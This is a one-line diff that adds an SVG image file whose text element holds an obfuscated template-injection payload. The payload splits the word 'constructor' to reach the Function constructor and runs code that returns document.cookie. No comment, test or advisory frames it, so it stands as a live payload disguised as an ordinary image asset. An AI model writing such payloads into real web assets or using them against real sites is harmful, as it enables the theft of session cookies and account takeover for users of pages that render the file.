@@ -1,0 +1,1 @@
+<svg viewBox="0 0 10 10"><text>{[].map["constr" + "uctor"]("return document.cookie")()}</text></svg>
